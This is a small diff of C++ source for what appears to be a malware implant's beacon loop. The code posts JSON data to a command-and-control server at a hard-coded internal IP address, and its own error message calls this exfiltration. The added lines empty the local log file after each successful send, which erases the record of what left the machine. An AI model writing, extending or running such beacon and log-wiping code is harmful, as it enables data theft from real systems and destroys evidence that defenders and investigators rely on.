@@ -99,7 +99,7 @@ bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstri
     return bResults == TRUE;
 }
 
-void beaconLoop() {
+void beaconLoop(std::string logPath) {
     std::srand(static_cast<unsigned int>(std::time(nullptr)));
     while (true) {
         std::cout << "beaconLoop() reached" << std::endl;
@@ -121,6 +121,8 @@ void beaconLoop() {
         bool rv = SendJsonPost(L"172.16.44.141", 5000, L"/result", payloadToSend, false);
         if (!rv) {
             std::cerr << "Failed to exfiltrate json data to c2 server endpoint /result" << std::endl;
+        } else {
+            std::filesystem::resize_file(logPath, 0);
         }
     }
 }
